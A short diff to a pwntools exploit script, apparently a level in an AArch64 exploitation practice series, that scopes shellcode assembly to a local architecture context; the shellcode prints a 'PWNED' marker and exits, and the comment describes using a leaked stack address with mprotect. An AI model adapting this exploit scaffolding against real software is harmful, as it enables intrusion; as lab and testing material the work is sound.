@@ -12,18 +12,20 @@ def run_level17() -> bool:
     スタックのページアドレスは Lv6 のリーク（保存 x29）から分かる。
     """
     elf = ELF("./hello_aarch64_read", checksec=False)
-    sc = asm("""
-        adr x1, msg
-        mov x0, #1
-        mov x2, #22
-        mov x8, #64
-        svc #0
-        mov x0, #0
-        mov x8, #93
-        svc #0
-    msg:
-        .ascii "PWNED_MPROTECT_AARCH64"
-    """)
+    # グローバルの arch に頼らない（import 順でアセンブラが変わる。T432）。
+    with context.local(arch="aarch64", os="linux"):
+        sc = asm("""
+            adr x1, msg
+            mov x0, #1
+            mov x2, #22
+            mov x8, #64
+            svc #0
+            mov x0, #0
+            mov x8, #93
+            svc #0
+        msg:
+            .ascii "PWNED_MPROTECT_AARCH64"
+        """)
 
     for attempt in range(1, 16):
         io = process("./hello_aarch64_read", stdout=PIPE)
